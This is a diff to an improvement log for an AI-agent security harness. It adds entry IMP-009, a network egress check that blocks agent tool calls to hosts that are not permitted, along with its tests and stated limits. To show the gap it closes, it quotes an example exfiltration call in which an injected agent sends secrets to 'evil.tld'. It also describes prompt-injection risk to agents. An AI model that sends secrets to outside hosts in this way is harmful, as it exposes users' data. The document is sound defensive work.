@@ -14,8 +14,8 @@ version-controlled source of truth for the improvement process.
 
 | Metric | Count |
 |---|---|
-| Total items | 8 |
-| Done | 8 |
+| Total items | 9 |
+| Done | 9 |
 | In progress / partial | 0 |
 | Proposed (unvalidated) | 0 |
 | Unplanned defects fixed (CI-caught) | 1 |
@@ -260,3 +260,55 @@ enforcement *inside* it. Hygiene is P1/P2 and release-blocking, so it leads.
 - **Dependencies:** IMP-004/5/6/7 (done). **Risks/limitations:** budgets are checked
   at the gate + per-loop-iteration (not mid-model-call); default cost ceiling $5/session
   (operator-tunable). Stayed generic in `harness/`; tenant caps live in config.
+
+### IMP-009 — Network egress enforcement (LLM02 — exfiltration & SSRF) — **P1** — `done` ✅
+- **Research (cycle 8, 2027-01-02).** Fresh review of current agentic-AI-security
+  guidance — **OWASP Top 10 for Agentic Applications (2026)**, Cloud Security
+  Alliance (the Nov-2026 Muse egress-gate bypass note), and practitioner analyses —
+  all converge on egress as a first-class **security boundary**: enforce per-host
+  destination policy at the egress layer, which blocks both data exfiltration and
+  SSRF. Honest caveat from the sources, recorded: a destination allowlist does not
+  inspect request *content* (exfil can ride a well-formed call to a permitted host),
+  so it must layer with content inspection.
+- **Verified-first — declared-but-unenforced (same pattern as IMP-008).** Every
+  `GuardrailProfile` already declared `execution.network_egress`
+  (`mode: deny|scope-only|allowlist` + `allow_domains`), and all three shipped
+  profiles configured it — but it was enforced **only** by the onboarding sandbox's
+  `EgressLogProxy` (for *imported-agent validation*), never by the running fortress's
+  guardrail engine. `harness/tools/core.py` admitted it in a comment: `http_get` was
+  "egress-gated later … (Phase 5)". So an injected/ confused fortress agent could
+  exfiltrate via `http_get(url="https://evil.tld/?q=<secrets>")` — the third leg of
+  the lethal trifecta — gated by nothing at the engine.
+- **Delivered:**
+  - **`harness/guardrails/checks/network_check.py`** — a new engine check
+    (appended to `DEFAULT_CHECKS`) that owns outbound network destinations for
+    `tool_call` and `sandbox_command`. Extracts destinations generically (URL scheme
+    or destination-key in tool args; scheme-URLs in sandbox commands; explicit
+    `meta.network_destinations`) — no tool names hard-coded, so it governs any
+    imported agent's tools. Enforces the profile policy: `deny` → block all;
+    `allowlist` → only `allow_domains` (exact/subdomain); `scope-only` → only hosts
+    in the human-authorized scope (`ctx.authorized_scopes`) + `allow_domains`.
+    **Fail-closed** on an unparseable destination or unknown mode; **abstains** on
+    non-networked actions (so nothing else is affected).
+  - **Scope wiring.** `SessionGuard` gained `authorized_scopes`, populated by
+    `runtime.build_agent` from `ScopeStore` (the human rules-of-engagement gate), and
+    threaded into `EvalContext`. Engine stays a pure leaf (no I/O in the check).
+  - Corrected the stale `http_get` comments in `harness/tools/core.py`.
+- **Research refs:** OWASP Top 10 for Agentic Applications (2026); CSA research note
+  on the Meta Muse Sentinel egress-gate bypass (Nov 2026); "AI agents turn egress
+  into a security boundary"; the lethal-trifecta framing (docs/SECURITY.md).
+- **Acceptance criteria:** ✅ outbound to a non-permitted host is denied at the gate;
+  ✅ default-deny; ✅ `allowlist`/`scope-only`/subdomain semantics correct; ✅ audited
+  (engine path); ✅ fail-closed; ✅ generic in `harness/` (tenant allow-lists/scopes in
+  config); ✅ offline suite unaffected.
+- **Validation evidence:** 7 new offline tests (abstain on non-networked; deny-mode
+  blocks all; allowlist permits domain+subdomain only; scope-only honours authorized
+  scope + default-deny on empty scope; fail-closed on unparseable; sandbox-URL gating;
+  **end-to-end `SessionGuard` gate** denies out-of-scope exfil, permits in-scope). Full
+  suite **296 passed, 2 skipped**; ruff/black clean; offline `demo` re-run green
+  (demo uses no networked tools → check abstains).
+- **Dependencies:** IMP-008 (capability track). **Risks/limitations:** destination
+  policy does not inspect content (layers with the Output Guard + sandbox proxy —
+  documented in the check); bare hosts inside arbitrary shell commands are left to the
+  sandbox egress proxy (only scheme-URLs are gated at the engine); authorized scope is
+  read at build time (a bounded session).
